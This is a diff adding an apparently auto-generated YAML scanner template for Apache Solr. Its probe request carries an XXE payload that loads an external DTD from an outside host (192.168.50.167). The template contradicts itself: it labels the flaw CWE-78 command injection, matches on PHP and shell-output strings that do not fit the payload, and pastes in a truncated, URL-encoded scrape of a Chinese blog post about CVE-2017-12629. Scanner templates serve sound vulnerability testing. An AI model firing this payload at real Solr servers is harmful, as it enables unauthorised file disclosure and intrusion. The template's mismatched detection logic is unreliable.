@@ -1,0 +1,106 @@
+Id:
+VulnIde: 'vuln-Tss-6227'
+Name: 'Apache Solr 漏洞总结'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/solr/demo/select?&q=%3C%3fxml+version%3d%221.0%22+%3f%3E%3C!DOCTYPE+root[%3C!ENTITY+%25+ext+SYSTEM+%22http%3a%2f%2f192.168.50.167%2f1.dtd%22%3E%25ext%3b%25ent%3b]%3E%3Cr%3E%26data%3b%3C%2fr%3E&wt=xml&defType=xmlparser'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:82.0) Gecko/20100101 Firefox/82.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Solr 漏洞总结
+  
+  【复现要点（语料节选）】
+  %3Cblockquote%3E
+  %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/mg1Q4Lnu01AC6IWCpElSnw"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  %3Cp%3E%3Cstrong%3EApache Solr 简介%3C/strong%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EApache Solr 中存储的资源是以 Document 为对象进行存储的。每个文档由一系列的 Field 构成，每个 Field 表示资源的一个属性。Solr 中的每个 Document 需要有能唯一标识其自身的属性，默认情况下这个属性的名字是 id，在 Schema 配置文件中使用：<uniqueKey>id</uniqueKey>进行描述。
+  Solr是一个高性能，采用Java5开发，基于Lucene的全文搜索服务器。Solr是一个独立的企业级搜索应用服务器，很多企业运用solr开源服务。原理大致是文档通过Http利用XML加到一个搜索集合中。查询该集合也是通过 http收到一个XML/JSON响应来实现。它的主要特性包括：高效、灵活的缓存功能，垂直搜索功能，高亮显示搜索结果，通过索引复制来提高可用性，提 供一套强大Data Schema来定义字段，类型和设置文本分析，提供基于Web的管理界面等。
+  %3C/pre%3E
+  %3Cp%3E%3Cstrong%3E漏洞汇总%3C/strong%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719680178592451.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3ECVE-2017-12629 远程命令执行漏洞%3C/strong%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E漏洞简述%3C/strong%3E%3C/p%3E
+  %3Cp%3E    Apache Solr 是 Apache 开发的一个开源的基于 Lucene 的全文搜索服务器。其集合的配置方法（config 路径）可以增加和修改监听器，通过 RunExecutableListener 执行任意系统命令。%3C/p%3E
+  %3Cp%3E%3Cstrong%3E漏洞影响版本%3C/strong%3E%3C/p%3E
+  %3Cp%3E    Apache Solr 是 Apache 开发的一个开源
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12190）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112190
+  https://mp.weixin.qq.com/s/mg1Q4Lnu01AC6IWCpElSnw
+  https://stackoverflow.com/feeds/tag/solr
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Solr 漏洞总结
+    Description: |
+      【语料描述】Apache Solr 漏洞总结
+      
+      【复现要点（语料节选）】
+      %3Cblockquote%3E
+      %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/mg1Q4Lnu01AC6IWCpElSnw"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      %3Cp%3E%3Cstrong%3EApache Solr 简介%3C/strong%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EApache Solr 中存储的资源是以 Document 为对象进行存储的。每个文档由一系列的 Field 构成，每个 Field 表示资源的一个属性。Solr 中的每个 Document 需要有能唯一标识其自身的属性，默认情况下这个属性的名字是 id，在 Schema 配置文件中使用：<uniqueKey>id</uniqueKey>进行描述。
+      Solr是一个高性能，采用Java5开发，基于Lucene的全文搜索服务器。Solr是一个独立的企业级搜索应用服务器，很多企业运用solr开源服务。原理大致是文档通过Http利用XML加到一个搜索集合中。查询该集合也是通过 http收到一个XML/JSON响应来实现。它的主要特性包括：高效、灵活的缓存功能，垂直搜索功能，高亮显示搜索结果，通过索引复制来提高可用性，提 供一套强大Data Schema来定义字段，类型和设置文本分析，提供基于Web的管理界面等。
+      %3C/pre%3E
+      %3Cp%3E%3Cstrong%3E漏洞汇总%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719680178592451.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3ECVE-2017-12629 远程命令执行漏洞%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E漏洞简述%3C/strong%3E%3C/p%3E
+      %3Cp%3E    Apache Solr 是 Apache 开发的一个开源的基于 Lucene 的全文搜索服务器。其集合的配置方法（config 路径）可以增加和修改监听器，通过 RunExecutableListener 执行任意系统命令。%3C/p%3E
+      %3Cp%3E%3Cstrong%3E漏洞影响版本%3C/strong%3E%3C/p%3E
+      %3Cp%3E    Apache Solr 是 Apache 开发的一个开源
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12190）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12190)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12190). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
